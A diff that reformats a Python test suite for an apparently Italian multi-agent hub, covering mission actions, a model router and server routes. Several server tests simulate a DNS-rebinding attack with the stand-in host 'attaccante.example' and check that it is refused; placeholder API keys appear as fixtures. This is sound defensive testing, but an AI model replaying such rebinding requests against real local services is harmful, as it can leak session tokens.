-        outcome = self.mission().execute({"azione": "crea_agente", "nome": "Bruno",
-                                          "provider": "ollama"})
+        outcome = self.mission().execute(
+            {"azione": "crea_agente", "nome": "Bruno", "provider": "ollama"}
+        )
         self.assertIn("riusalo", outcome)
 
     def test_it_switches_an_agent_off_and_never_deletes_it(self):
         agent = self.store.add_agent(name="Scarso")
-        outcome = self.mission().execute({"azione": "spegni_agente",
-                                          "agente": "Scarso"})
+        outcome = self.mission().execute({"azione": "spegni_agente", "agente": "Scarso"})
         self.assertIn("non cancellato", outcome)
         self.assertIsNotNone(self.store.agent(agent["id"]))
         self.assertFalse(self.store.agent(agent["id"])["enabled"])
 
     def test_an_unknown_action_is_refused_without_drama(self):
-        self.assertIn("sconosciuta",
-                      self.mission().execute({"azione": "licenzia_operatore"}))
+        self.assertIn("sconosciuta", self.mission().execute({"azione": "licenzia_operatore"}))
 
     def test_an_agent_it_created_carries_the_mission_that_made_it(self):
         mission = self.mission()
-        mission.execute({"azione": "crea_agente", "nome": "Nuovo",
-                         "provider": "ollama", "modello": "m", "ruolo": "prova"})
+        mission.execute(
+            {
+                "azione": "crea_agente",
+                "nome": "Nuovo",
+                "provider": "ollama",
+                "modello": "m",
+                "ruolo": "prova",
+            }
+        )
         agent = mission._agent_named("Nuovo")
         self.assertEqual(agent["params"]["createdBy"], mission.thread)
         self.assertEqual(agent["role"], "prova")
@@ -3227,8 +3588,7 @@ class TestMissionDirector(MissionCase):
         self.assertFalse(mission.running)
 
     def test_richiedi_without_what_is_refused(self):
-        self.assertIn("senza descrivere",
-                      self.mission().execute({"azione": "richiedi"}))
+        self.assertIn("senza descrivere", self.mission().execute({"azione": "richiedi"}))
 
     def test_leggi_file_lists_and_reads_the_project(self):
         with tempfile.TemporaryDirectory() as tmp:
@@ -3245,19 +3605,22 @@ class TestMissionDirector(MissionCase):
             self.store.set_setting("cartella_progetto", tmp)
             mission = self.mission()
             outcome = mission.execute(
-                {"azione": "scrivi_file", "percorso": "out/nota.txt",
-                 "testo": "lavoro finito\n"})
+                {"azione": "scrivi_file", "percorso": "out/nota.txt", "testo": "lavoro finito\n"}
+            )
             self.assertTrue(outcome.startswith("ok"), outcome)
             self.assertTrue((Path(tmp) / "out" / "nota.txt").exists())
 
     def test_affida_runs_a_nested_mission(self):
-        self.install(FakeProvider(reply=lambda a, m:
-            "```hub\n[{\"azione\": \"fine\", \"motivo\": \"sotto-fatto\"}]\n```"))
-        self.store.add_agent(name="SubCapo", kind="api", provider="deepseek",
-                             model="m")
+        self.install(
+            FakeProvider(
+                reply=lambda a, m: '```hub\n[{"azione": "fine", "motivo": "sotto-fatto"}]\n```'
+            )
+        )
+        self.store.add_agent(name="SubCapo", kind="api", provider="deepseek", model="m")
         mission = self.mission()
-        outcome = mission.execute({"azione": "affida", "agente": "SubCapo",
-                                   "obiettivo": "sistema il tetto"})
+        outcome = mission.execute(
+            {"azione": "affida", "agente": "SubCapo", "obiettivo": "sistema il tetto"}
+        )
         self.assertIn("sotto-fatto", outcome)
 
 
@@ -3265,16 +3628,18 @@ class TestRouter(HubCase):
     """Il router: un modello sceglie a quale altro modello girare la richiesta."""
 
     def _credential_id(self) -> str:
-        return self.store.add_credential(
-            "deepseek", "principale", "sk-segretissima12345")["id"]
+        return self.store.add_credential("deepseek", "principale", "sk-segretissima12345")["id"]
 
     def _router_agent(self) -> dict:
-        return self.store.add_agent(name="Router", kind="api", provider="deepseek",
-                                    model="deepseek-flash", role="router")
+        return self.store.add_agent(
+            name="Router", kind="api", provider="deepseek", model="deepseek-flash", role="router"
+        )
 
     def test_parse_decision_reads_the_block(self):
-        text = ('```hub\n{"provider": "deepseek", "modello": "deepseek-flash",'
-                ' "chiave": "x", "motivo": "semplice"}\n```')
+        text = (
+            '```hub\n{"provider": "deepseek", "modello": "deepseek-flash",'
+            ' "chiave": "x", "motivo": "semplice"}\n```'
+        )
         decision = router.parse_decision(text)
         self.assertEqual(decision["provider"], "deepseek")
         self.assertEqual(decision["modello"], "deepseek-flash")
@@ -3290,8 +3655,8 @@ class TestRouter(HubCase):
     def test_valid_target_rejects_unknown_models(self):
         cred_id = self._credential_id()
         target, why = router._valid_target(
-            self.store, {"provider": "deepseek", "modello": "inesistente",
-                         "chiave": cred_id})
+            self.store, {"provider": "deepseek", "modello": "inesistente", "chiave": cred_id}
+        )
         self.assertIsNone(target)
         self.assertIn("catalogo", why)
 
@@ -3301,8 +3666,10 @@ class TestRouter(HubCase):
 
         def reply(a, m):
             if a.get("name") == "Router":
-                return ('```hub\n{"provider": "deepseek", "modello": "deepseek-flash",'
-                        ' "chiave": "' + cred_id + '", "motivo": "semplice"}\n```')
+                return (
+                    '```hub\n{"provider": "deepseek", "modello": "deepseek-flash",'
+                    ' "chiave": "' + cred_id + '", "motivo": "semplice"}\n```'
+                )
             return "risposta inoltrata"
 
         self.install(FakeProvider(reply=reply))
@@ -3323,30 +3690,34 @@ class TestRouter(HubCase):
 
         def reply(a, m):
             if a.get("name") == "Capo":
-                return ('```hub\n{"provider": "deepseek", "modello": "deepseek-flash",'
-                        ' "chiave": "' + cred_id + '", "motivo": "semplice"}\n```')
+                return (
+                    '```hub\n{"provider": "deepseek", "modello": "deepseek-flash",'
+                    ' "chiave": "' + cred_id + '", "motivo": "semplice"}\n```'
+                )
             return "risposta inoltrata"
 
         self.install(FakeProvider(reply=reply))
         mission = mission_module.Mission(
-            self.store, self.hub, self.events.append,
-            self.store.add_agent(name="Capo", kind="api", provider="deepseek",
-                                 model="deepseek-flash", role="dirige"),
-            "fai il lavoro", mission_module.Limits())
+            self.store,
+            self.hub,
+            self.events.append,
+            self.store.add_agent(
+                name="Capo", kind="api", provider="deepseek", model="deepseek-flash", role="dirige"
+            ),
+            "fai il lavoro",
+            mission_module.Limits(),
+        )
         outcome = mission.execute({"azione": "instrada", "messaggio": "somma 2+2"})
         self.assertIn("deepseek-flash", outcome)
         self.assertIn("risposta inoltrata", outcome)
 
 
-
-
 class TestMissionWork(MissionCase):
-
     def test_it_can_configure_an_agent_it_already_has(self):
         self.store.add_agent(name="Bruno", role="vecchio")
-        outcome = self.mission().execute({
-            "azione": "configura", "agente": "Bruno", "ruolo": "nuovo",
-            "capacita": ["analisi"]})
+        outcome = self.mission().execute(
+            {"azione": "configura", "agente": "Bruno", "ruolo": "nuovo", "capacita": ["analisi"]}
+        )
         self.assertTrue(outcome.startswith("ok"), outcome)
         agent = self.store.agents()[0]
         self.assertEqual(agent["role"], "nuovo")
@@ -3355,15 +3726,17 @@ class TestMissionWork(MissionCase):
     def test_it_can_ask_one_agent_and_read_the_answer(self):
         self.install(FakeProvider(reply=lambda agent, m: "la mia risposta"))
         self.store.add_agent(name="Dora")
-        outcome = self.mission().execute({"azione": "chiedi", "agente": "Dora",
-                                          "messaggio": "che ne pensi?"})
+        outcome = self.mission().execute(
+            {"azione": "chiedi", "agente": "Dora", "messaggio": "che ne pensi?"}
+        )
         self.assertIn("la mia risposta", outcome)
 
     def test_an_agent_that_fails_is_reported_as_a_failure(self):
         self.install(FakeProvider(fail="chiave rifiutata"))
         self.store.add_agent(name="Rotto")
-        outcome = self.mission().execute({"azione": "chiedi", "agente": "Rotto",
-                                          "messaggio": "ciao"})
+        outcome = self.mission().execute(
+            {"azione": "chiedi", "agente": "Rotto", "messaggio": "ciao"}
+        )
         self.assertIn("errore dall'agente", outcome)
         self.assertIn("chiave rifiutata", outcome)
 
@@ -3372,49 +3745,94 @@ class TestMissionWork(MissionCase):
         self.store.add_agent(name="Bruno")
         self.store.add_agent(name="Dora")
         mission = self.mission()
-        self.assertTrue(mission.execute({
-            "azione": "crea_stanza", "nome": "Sala", "argomento": "il rilascio",
-            "membri": ["Bruno", "Dora"]}).startswith("ok"))
-        outcome = mission.execute({"azione": "fai_parlare", "stanza": "Sala",
-                                   "messaggio": "partite", "giri": 1})
+        self.assertTrue(
+            mission.execute(
+                {
+                    "azione": "crea_stanza",
+                    "nome": "Sala",
+                    "argomento": "il rilascio",
+                    "membri": ["Bruno", "Dora"],
+                }
+            ).startswith("ok")
+        )
+        outcome = mission.execute(
+            {"azione": "fai_parlare", "stanza": "Sala", "messaggio": "partite", "giri": 1}
+        )
         self.assertIn("parere di Bruno", outcome)
         self.assertIn("parere di Dora", outcome)
 
     def test_a_room_of_ghosts_is_refused(self):
-        outcome = self.mission().execute({"azione": "crea_stanza", "nome": "Vuota",
-                                          "membri": ["NonEsiste"]})
+        outcome = self.mission().execute(
+            {"azione": "crea_stanza", "nome": "Vuota", "membri": ["NonEsiste"]}
+        )
         self.assertIn("senza membri", outcome)
 
 
 class TestMissionLoop(MissionCase):
-
     def run_with(self, script: list[str], **limits) -> dict:
         provider = ScriptedBoss(script)
         self.install(provider)
         mission = mission_module.Mission(
-            self.store, self.hub, self.events.append, self.boss_agent(),
-            "prepara una recensione del progetto", mission_module.Limits(**limits))
+            self.store,
+            self.hub,
+            self.events.append,
+            self.boss_agent(),
+            "prepara una recensione del progetto",
+            mission_module.Limits(**limits),
+        )
         result = mission.run()
         return {"result": result, "provider": provider, "mission": mission}
 
     def test_a_director_assembles_a_team_makes_it_work_and_closes(self):
         self.store.add_credential("deepseek", "principale", "sk-12345678")
         key = self.store.credentials()[0]["id"]
-        run = self.run_with([
-            action_block([
-                {"azione": "crea_agente", "nome": "Critico", "provider": "deepseek",
-                 "modello": "deepseek-v4-pro", "chiave": key,
-                 "ruolo": "trova i difetti", "capacita": ["revisione"]},
-                {"azione": "crea_agente", "nome": "Scrittore", "provider": "deepseek",
-                 "modello": "deepseek-flash", "chiave": key,
-                 "ruolo": "scrive il testo", "capacita": ["stesura"]},
-            ]),
-            action_block([{"azione": "crea_stanza", "nome": "Redazione",
-                           "membri": ["Critico", "Scrittore"]}]),
-            action_block([{"azione": "fai_parlare", "stanza": "Redazione",
-                           "messaggio": "scrivete la recensione", "giri": 1}]),
-            action_block([{"azione": "fine", "motivo": "recensione pronta"}]),
-        ], max_rounds=6)
+        run = self.run_with(
+            [
+                action_block(
+                    [
+                        {
+                            "azione": "crea_agente",
+                            "nome": "Critico",
+                            "provider": "deepseek",
+                            "modello": "deepseek-v4-pro",
+                            "chiave": key,
+                            "ruolo": "trova i difetti",
+                            "capacita": ["revisione"],
+                        },
+                        {
+                            "azione": "crea_agente",
+                            "nome": "Scrittore",
+                            "provider": "deepseek",
+                            "modello": "deepseek-flash",
+                            "chiave": key,
+                            "ruolo": "scrive il testo",
+                            "capacita": ["stesura"],
+                        },
+                    ]
+                ),
+                action_block(
+                    [
+                        {
+                            "azione": "crea_stanza",
+                            "nome": "Redazione",
+                            "membri": ["Critico", "Scrittore"],
+                        }
+                    ]
+                ),
+                action_block(
+                    [
+                        {
+                            "azione": "fai_parlare",
+                            "stanza": "Redazione",
+                            "messaggio": "scrivete la recensione",
+                            "giri": 1,
+                        }
+                    ]
+                ),
+                action_block([{"azione": "fine", "motivo": "recensione pronta"}]),
+            ],
+            max_rounds=6,
+        )
 
         self.assertEqual(len(run["result"]["created"]), 2)
         self.assertEqual(run["result"]["why"], "recensione pronta")
@@ -3430,33 +3848,50 @@ class TestMissionLoop(MissionCase):
         self.assertEqual(len(room["members"]), 2)
         self.assertGreaterEqual(len(self.store.messages("room:" + room["id"])), 3)
 
-        self.assertEqual(run["provider"].boss_turns, 4,
-                         "it must stop at 'fine', not burn the remaining moves")
+        self.assertEqual(
+            run["provider"].boss_turns, 4, "it must stop at 'fine', not burn the remaining moves"
+        )
 
     def test_the_outcome_of_each_move_comes_back_to_the_director(self):
-        run = self.run_with([
-            action_block([{"azione": "crea_agente", "nome": "Senza",
-                           "provider": "deepseek", "modello": "x"}]),
-            action_block([{"azione": "fine", "motivo": "rinuncio"}]),
-        ], max_rounds=4)
+        run = self.run_with(
+            [
+                action_block(
+                    [
+                        {
+                            "azione": "crea_agente",
+                            "nome": "Senza",
+                            "provider": "deepseek",
+                            "modello": "x",
+                        }
+                    ]
+                ),
+                action_block([{"azione": "fine", "motivo": "rinuncio"}]),
+            ],
+            max_rounds=4,
+        )
         second_prompt = said(run["provider"].calls[1]["messages"][0])
-        self.assertIn("credenziale", second_prompt,
-                      "a director that cannot read the refusal cannot correct it")
+        self.assertIn(
+            "credenziale",
+            second_prompt,
+            "a director that cannot read the refusal cannot correct it",
+        )
 
     def test_a_director_that_only_talks_runs_out_of_moves(self):
-        run = self.run_with(["Sto ancora riflettendo.", "Rifletto ancora."],
-                            max_rounds=2)
+        run = self.run_with(["Sto ancora riflettendo.", "Rifletto ancora."], max_rounds=2)
         self.assertEqual(run["result"]["why"], "esaurite le mosse concesse")
         self.assertEqual(self.store.agents()[0]["name"], "Capo")
 
     def test_every_move_is_written_into_the_mission_thread(self):
-        run = self.run_with([
-            action_block([{"azione": "crea_agente", "nome": "Uno",
-                           "provider": "ollama", "modello": "m"}]),
-            action_block([{"azione": "fine", "motivo": "basta"}]),
-        ], max_rounds=3)
-        written = " ".join(m["text"] for m in
-                           self.store.messages(run["result"]["thread"]))
+        run = self.run_with(
+            [
+                action_block(
+                    [{"azione": "crea_agente", "nome": "Uno", "provider": "ollama", "modello": "m"}]
+                ),
+                action_block([{"azione": "fine", "motivo": "basta"}]),
+            ],
+            max_rounds=3,
+        )
+        written = " ".join(m["text"] for m in self.store.messages(run["result"]["thread"]))
         self.assertIn("creato Uno", written)
         self.assertIn("Missione chiusa", written)
 
@@ -3469,6 +3904,7 @@ class TestMissionLoop(MissionCase):
 
 
 # ----------------------------------------------------------------- server
+
 
 class ServerCase(unittest.TestCase):
     """Boots the real server on an ephemeral port, on its own database."""
@@ -3524,13 +3960,16 @@ class TestServer(ServerCase):
 
     def test_login_rejects_a_wrong_password_and_accepts_the_right_one(self):
         self.server_module._ensure_admin()
-        status, body = self.call("POST", "/api/login",
-                                 {"username": "admin", "password": "sbagliata"},
-                                 token=False)
+        status, body = self.call(
+            "POST", "/api/login", {"username": "admin", "password": "sbagliata"}, token=False
+        )
         self.assertEqual(status, 401)
         status, body = self.call(
-            "POST", "/api/login",
-            {"username": "admin", "password": self.server_module.TOKEN}, token=False)
+            "POST",
+            "/api/login",
+            {"username": "admin", "password": self.server_module.TOKEN},
+            token=False,
+        )
         self.assertEqual(status, 200)
         self.assertIn("token", body)
         self.assertEqual(body["user"]["role"], "admin")
@@ -3538,13 +3977,13 @@ class TestServer(ServerCase):
     def test_an_operator_cannot_manage_users(self):
         self.server_module._ensure_admin()
         status, body = self.call(
-            "POST", "/api/users",
-            {"username": "luca_multi", "password": "pw", "role": "operator"})
+            "POST", "/api/users", {"username": "luca_multi", "password": "pw", "role": "operator"}
+        )
         self.assertEqual(status, 200)
         user_id = body["user"]["id"]
-        status, body = self.call("POST", "/api/login",
-                                 {"username": "luca_multi", "password": "pw"},
-                                 token=False)
+        status, body = self.call(
+            "POST", "/api/login", {"username": "luca_multi", "password": "pw"}, token=False
+        )
         self.assertEqual(status, 200)
         session = body["token"]
         status, _ = self.call("GET", "/api/users", token=session)
@@ -3555,14 +3994,14 @@ class TestServer(ServerCase):
     def test_operators_see_only_their_own_agents(self):
         self.server_module._ensure_admin()
         self.call("POST", "/api/agents", {"name": "Admin1"})
-        self.call("POST", "/api/users",
-                  {"username": "maria_multi", "password": "pw", "role": "operator"})
-        status, body = self.call("POST", "/api/login",
-                                 {"username": "maria_multi", "password": "pw"},
-                                 token=False)
+        self.call(
+            "POST", "/api/users", {"username": "maria_multi", "password": "pw", "role": "operator"}
+        )
+        status, body = self.call(
+            "POST", "/api/login", {"username": "maria_multi", "password": "pw"}, token=False
+        )
         session = body["token"]
-        status, body = self.call("POST", "/api/agents", {"name": "Maria1"},
-                                 token=session)
+        status, body = self.call("POST", "/api/agents", {"name": "Maria1"}, token=session)
         self.assertEqual(status, 200)
         status, body = self.call("GET", "/api/agents", token=session)
         self.assertEqual([a["name"] for a in body["agents"]], ["Maria1"])
@@ -3573,9 +4012,10 @@ class TestServer(ServerCase):
 
     def test_workflows_roundtrip_over_http(self):
         status, body = self.call(
-            "POST", "/api/workflows",
-            {"name": "Flusso", "graph": {"nodes": [{"id": "n1", "type": "end"}],
-                                          "edges": []}})
+            "POST",
+            "/api/workflows",
+            {"name": "Flusso", "graph": {"nodes": [{"id": "n1", "type": "end"}], "edges": []}},
+        )
         self.assertEqual(status, 200)
         wf_id = body["workflow"]["id"]
         status, body = self.call("GET", "/api/workflows")
@@ -3587,9 +4027,10 @@ class TestServer(ServerCase):
 
     def test_an_invalid_workflow_is_refused_over_http(self):
         status, body = self.call(
-            "POST", "/api/workflows",
-            {"name": "Rotto", "graph": {"nodes": [{"id": "n1", "type": "agent"}],
-                                          "edges": []}})
+            "POST",
+            "/api/workflows",
+            {"name": "Rotto", "graph": {"nodes": [{"id": "n1", "type": "agent"}], "edges": []}},
+        )
         self.assertEqual(status, 400)
         self.assertIn("error", body)
 
@@ -3612,8 +4053,9 @@ class TestServer(ServerCase):
         self.assertIn(self.server_module.TOKEN, page)
 
     def test_a_credential_posted_over_http_never_comes_back(self):
-        status, body = self.call("POST", "/api/credentials",
-                                 {"provider": "deepseek", "secret": "sk-http12345678"})
+        status, body = self.call(
+            "POST", "/api/credentials", {"provider": "deepseek", "secret": "sk-http12345678"}
+        )
         self.assertEqual(status, 200)
         self.assertNotIn("sk-http12345678", json.dumps(body))
         self.assertEqual(body["credential"]["hint"], "...5678")
@@ -3626,29 +4068,37 @@ class TestServer(ServerCase):
         self.assertIn("nome", body["error"])
 
     def test_state_says_whether_an_agent_can_actually_be_used(self):
-        _, created = self.call("POST", "/api/agents",
-                               {"name": "Incompleto", "kind": "api",
-                                "provider": "deepseek"})
+        _, created = self.call(
+            "POST", "/api/agents", {"name": "Incompleto", "kind": "api", "provider": "deepseek"}
+        )
         self.assertFalse(created["agent"]["ready"])
         self.assertTrue(created["agent"]["why"])
 
     def test_end_to_end_a_terminal_agent_answers_through_the_api(self):
         command = _script(ECHO_SCRIPT)
-        _, created = self.call("POST", "/api/agents",
-                               {"name": "Eco", "kind": "terminal",
-                                "params": {"command": command},
-                                "role": "ripete quello che sente"})
+        _, created = self.call(
+            "POST",
+            "/api/agents",
+            {
+                "name": "Eco",
+                "kind": "terminal",
+                "params": {"command": command},
+                "role": "ripete quello che sente",
+            },
+        )
         agent_id = created["agent"]["id"]
         self.assertTrue(created["agent"]["ready"])
 
-        status, said = self.call("POST", f"/api/agents/{agent_id}/say",
-                                 {"text": "prova end to end"})
+        status, said = self.call(
+            "POST", f"/api/agents/{agent_id}/say", {"text": "prova end to end"}
+        )
         self.assertEqual(status, 200)
         self.assertIn("jobId", said)
 
         def answered():
             _, body = self.call("GET", f"/api/messages?thread=agent:{agent_id}")
             return len(body["messages"]) >= 2
+
         self.assertTrue(_wait_for(answered, 20))
 
         _, body = self.call("GET", f"/api/messages?thread=agent:{agent_id}")
@@ -3660,17 +4110,18 @@ class TestServer(ServerCase):
     def test_an_empty_message_is_refused(self):
         _, created = self.call("POST", "/api/agents", {"name": "Muto"})
         status, body = self.call(
-            "POST", f"/api/agents/{created['agent']['id']}/say", {"text": "   "})
+            "POST", f"/api/agents/{created['agent']['id']}/say", {"text": "   "}
+        )
         self.assertEqual(status, 400)
 
     def test_the_event_stream_opens_with_a_snapshot_and_then_follows(self):
-        url = (f"http://127.0.0.1:{self.port}/events"
-               f"?token={self.server_module.TOKEN}")
+        url = f"http://127.0.0.1:{self.port}/events?token={self.server_module.TOKEN}"
         stream = urllib.request.urlopen(url, timeout=10)
         try:
             opening = stream.readline().decode("utf-8")
-            self.assertTrue(opening.startswith("retry:"),
-                            "the server must set the browser's retry interval")
+            self.assertTrue(
+                opening.startswith("retry:"), "the server must set the browser's retry interval"
+            )
             stream.readline()
             first = json.loads(stream.readline().decode("utf-8")[6:])
             self.assertEqual(first["kind"], "snapshot")
@@ -3682,15 +4133,13 @@ class TestServer(ServerCase):
                 if line.startswith("data:"):
                     seen.append(json.loads(line[6:])["kind"])
                     break
-            self.assertEqual(seen, ["rooms"],
-                             "creating a room must reach every watcher")
+            self.assertEqual(seen, ["rooms"], "creating a room must reach every watcher")
         finally:
             stream.close()
 
     def test_the_stream_is_closed_without_the_token(self):
         with self.assertRaises(urllib.error.HTTPError) as caught:
-            urllib.request.urlopen(f"http://127.0.0.1:{self.port}/events?token=x",
-                                   timeout=10)
+            urllib.request.urlopen(f"http://127.0.0.1:{self.port}/events?token=x", timeout=10)
         self.assertEqual(caught.exception.code, 403)
 
     def raw(self, path: str, host: str, token: bool = True):
@@ -3708,19 +4157,28 @@ class TestServer(ServerCase):
 
     def test_a_rebound_host_is_refused_even_with_the_right_token(self):
         self.assertEqual(self.raw("/api/state", "127.0.0.1"), 200)
-        self.assertEqual(self.raw("/api/state", "attaccante.example"), 403,
-                         "DNS rebinding: the Host header is the only thing that"
-                         " tells this request apart from a legitimate one")
+        self.assertEqual(
+            self.raw("/api/state", "attaccante.example"),
+            403,
+            "DNS rebinding: the Host header is the only thing that"
+            " tells this request apart from a legitimate one",
+        )
 
     def test_the_page_does_not_hand_the_token_to_a_rebound_host(self):
         self.assertEqual(self.raw("/", "127.0.0.1", token=False), 200)
-        self.assertEqual(self.raw("/", "attaccante.example", token=False), 403,
-                         "the page carries the token, so it needs the same guard")
+        self.assertEqual(
+            self.raw("/", "attaccante.example", token=False),
+            403,
+            "the page carries the token, so it needs the same guard",
+        )
 
     def test_the_stream_refuses_a_rebound_host(self):
         self.assertEqual(
-            self.raw(f"/events?token={self.server_module.TOKEN}",
-                     "attaccante.example", token=False), 403)
+            self.raw(
+                f"/events?token={self.server_module.TOKEN}", "attaccante.example", token=False
+            ),
+            403,
+        )
 
     def test_a_watcher_that_falls_behind_is_told_to_start_again(self):
         channel: queue.Queue = queue.Queue(maxsize=1)
@@ -3732,8 +4190,11 @@ class TestServer(ServerCase):
         finally:
             with self.server_module.SUBSCRIBERS_LOCK:
                 self.server_module.SUBSCRIBERS.remove(channel)
-        self.assertIs(channel.get_nowait(), self.server_module.RESYNC,
-                      "a full queue must end in a reconnection, not in silence")
+        self.assertIs(
+            channel.get_nowait(),
+            self.server_module.RESYNC,
+            "a full queue must end in a reconnection, not in silence",
+        )
 
     def test_the_models_route_serves_the_catalogue_of_a_service(self):
         _, body = self.call("GET", "/api/models?provider=deepseek")
@@ -3743,19 +4204,23 @@ class TestServer(ServerCase):
 
     def test_the_options_route_serves_the_menus_in_one_go(self):
         _, body = self.call("GET", "/api/options")
-        for key in ("providers", "capabilitySuggestions", "agentParams",
-                    "recipes", "mcpCatalog", "tts"):
+        for key in (
+            "providers",
+            "capabilitySuggestions",
+            "agentParams",
+            "recipes",
+            "mcpCatalog",
+            "tts",
+        ):
             self.assertIn(key, body)
         ids = {row["id"] for row in body["providers"]}
         self.assertIn("anthropic", ids)
-        self.assertIn("gemini", ids)          # via litellm, non solo il CATALOG
+        self.assertIn("gemini", ids)  # via litellm, non solo il CATALOG
         self.assertIn("azure", ids)
-        anthropic = next(row for row in body["providers"]
-                         if row["id"] == "anthropic")
+        anthropic = next(row for row in body["providers"] if row["id"] == "anthropic")
         self.assertTrue(anthropic["needsKey"])
         self.assertIn("claude-sonnet-5", anthropic["models"])
-        self.assertTrue(any(p["key"] == "temperature"
-                            for p in body["agentParams"]["api"]))
+        self.assertTrue(any(p["key"] == "temperature" for p in body["agentParams"]["api"]))
 
     def test_the_catalogue_route_lists_the_curated_mcp_servers(self):
         _, body = self.call("GET", "/api/catalog")
@@ -3771,35 +4236,39 @@ class TestServer(ServerCase):
         self.assertIn("asOf", body)
         ids = {row["id"] for row in body["providers"]}
         self.assertIn("anthropic", ids)
-        anthropic = next(row for row in body["providers"]
-                         if row["id"] == "anthropic")
+        anthropic = next(row for row in body["providers"] if row["id"] == "anthropic")
         self.assertTrue(anthropic["needsKey"])
-        sonnet = next(m for m in anthropic["models"]
-                      if m["id"] == "claude-sonnet-5")
+        sonnet = next(m for m in anthropic["models"] if m["id"] == "claude-sonnet-5")
         self.assertIsNotNone(sonnet["in"])
         self.assertIsNotNone(sonnet["out"])
         # un servizio senza riga nel listino non inventa un prezzo
-        openai = next(row for row in body["providers"]
-                      if row["id"] == "openai")
+        openai = next(row for row in body["providers"] if row["id"] == "openai")
         gpt = next(m for m in openai["models"] if m["id"] == "gpt-4o")
         self.assertIsNone(gpt["in"])
 
     def test_the_observability_route_returns_the_trace(self):
         self.server_module.STORE.add_message(
-            "agent:obs", "agent", "OsservatoreTest", "ciao traccia",
-            tokens_in=100, tokens_out=50, cost_usd=0.001, ms=120)
+            "agent:obs",
+            "agent",
+            "OsservatoreTest",
+            "ciao traccia",
+            tokens_in=100,
+            tokens_out=50,
+            cost_usd=0.001,
+            ms=120,
+        )
         _, body = self.call("GET", "/api/observability?limit=1000")
         self.assertIn("summary", body)
-        found = next(m for m in body["messages"]
-                     if m["author"] == "OsservatoreTest")
+        found = next(m for m in body["messages"] if m["author"] == "OsservatoreTest")
         self.assertEqual(found["agentName"], "OsservatoreTest")
         self.assertEqual(found["ms"], 120)
         self.assertEqual(found["tokensOut"], 50)
         self.assertEqual(found["tokensIn"], 100)
 
     def test_the_prompts_route_roundtrips_a_saved_prompt(self):
-        status, body = self.call("POST", "/api/prompts",
-                                 {"title": "revisione", "text": "rivedi questo codice"})
+        status, body = self.call(
+            "POST", "/api/prompts", {"title": "revisione", "text": "rivedi questo codice"}
+        )
         self.assertEqual(status, 200)
         pid = body["prompt"]["id"]
         _, listed = self.call("GET", "/api/prompts")
@@ -3810,8 +4279,11 @@ class TestServer(ServerCase):
         self.assertEqual(empty["prompts"], [])
 
     def test_the_knowledge_route_roundtrips_and_searches(self):
-        status, body = self.call("POST", "/api/knowledge",
-                                 {"title": "Guida", "text": "il server ascolta sulla porta 8801"})
+        status, body = self.call(
+            "POST",
+            "/api/knowledge",
+            {"title": "Guida", "text": "il server ascolta sulla porta 8801"},
+        )
         self.assertEqual(status, 200)
         doc_id = body["document"]["id"]
         _, listed = self.call("GET", "/api/knowledge")
@@ -3824,8 +4296,7 @@ class TestServer(ServerCase):
     def test_the_files_routes_list_read_and_save(self):
         folder = tempfile.mkdtemp()
         Path(folder, "esempio.py").write_bytes("x = 1\n".encode("utf-8"))
-        self.call("POST", "/api/settings",
-                  {"key": "cartella_progetto", "value": folder})
+        self.call("POST", "/api/settings", {"key": "cartella_progetto", "value": folder})
 
         _, tree = self.call("GET", "/api/files/tree")
         self.assertIn("esempio.py", [row["path"] for row in tree["entries"]])
@@ -3833,20 +4304,22 @@ class TestServer(ServerCase):
         _, opened = self.call("GET", "/api/files?path=esempio.py")
         self.assertEqual(opened["text"], "x = 1\n")
 
-        status, saved = self.call("POST", "/api/files",
-                                  {"path": "esempio.py", "text": "x = 2\n",
-                                   "mtime": opened["mtime"]})
+        status, saved = self.call(
+            "POST",
+            "/api/files",
+            {"path": "esempio.py", "text": "x = 2\n", "mtime": opened["mtime"]},
+        )
         self.assertEqual(status, 200)
-        self.assertEqual(Path(folder, "esempio.py").read_text(encoding="utf-8"),
-                         "x = 2\n")
+        self.assertEqual(Path(folder, "esempio.py").read_text(encoding="utf-8"), "x = 2\n")
 
-        status, refused = self.call("POST", "/api/files",
-                                    {"path": "esempio.py", "text": "x = 3\n",
-                                     "mtime": opened["mtime"]})
+        status, refused = self.call(
+            "POST",
+            "/api/files",
+            {"path": "esempio.py", "text": "x = 3\n", "mtime": opened["mtime"]},
+        )
         self.assertEqual(status, 409, "non sovrascrive una versione piu' nuova")
         self.assertIn("cambiato", refused["error"])
-        self.call("POST", "/api/settings",
-                  {"key": "cartella_progetto", "value": ""})
+        self.call("POST", "/api/settings", {"key": "cartella_progetto", "value": ""})
 
     def test_the_ledger_is_readable_and_verifiable_over_http(self):
         self.call("POST", "/api/permissions", {"key": "memoria", "state": "on"})
@@ -3863,8 +4336,18 @@ class TestServer(ServerCase):
     def test_the_panel_route_carries_everything_the_page_draws(self):
         status, body = self.call("GET", "/api/panel")
         self.assertEqual(status, 200)
-        for key in ("capabilities", "settings", "global", "agents", "waiting",
-                    "audit", "proposals", "servers", "spentToday", "paused"):
+        for key in (
+            "capabilities",
+            "settings",
+            "global",
+            "agents",
+            "waiting",
+            "audit",
+            "proposals",
+            "servers",
+            "spentToday",
+            "paused",
+        ):
             self.assertIn(key, body)
 
     def test_a_permission_can_be_changed_for_everyone_or_for_one(self):
@@ -3875,25 +4358,21 @@ class TestServer(ServerCase):
         _, panel = self.call("GET", "/api/panel")
         self.assertEqual(panel["global"]["comandi"], "on")
 
-        self.call("POST", "/api/permissions",
-                  {"key": "comandi", "state": "off", "agent": agent_id})
+        self.call("POST", "/api/permissions", {"key": "comandi", "state": "off", "agent": agent_id})
         _, panel = self.call("GET", "/api/panel")
         mine = [a for a in panel["agents"] if a["id"] == agent_id][0]
         self.assertEqual(mine["states"]["comandi"], "off")
 
-        self.call("POST", "/api/permissions",
-                  {"key": "comandi", "state": None, "agent": agent_id})
+        self.call("POST", "/api/permissions", {"key": "comandi", "state": None, "agent": agent_id})
         _, panel = self.call("GET", "/api/panel")
         mine = [a for a in panel["agents"] if a["id"] == agent_id][0]
         self.assertEqual(mine["states"]["comandi"], "on", "torna a seguire il generale")
         self.call("POST", "/api/permissions", {"key": "comandi", "state": "off"})
 
     def test_an_invented_permission_or_setting_is_refused(self):
-        status, _ = self.call("POST", "/api/permissions",
-                              {"key": "volare", "state": "on"})
+        status, _ = self.call("POST", "/api/permissions", {"key": "volare", "state": "on"})
         self.assertEqual(status, 400)
-        status, _ = self.call("POST", "/api/settings",
-                              {"key": "colore", "value": 3})
+        status, _ = self.call("POST", "/api/settings", {"key": "colore", "value": 3})
         self.assertEqual(status, 400)
 
     def test_the_brake_and_the_knobs_are_saved(self):
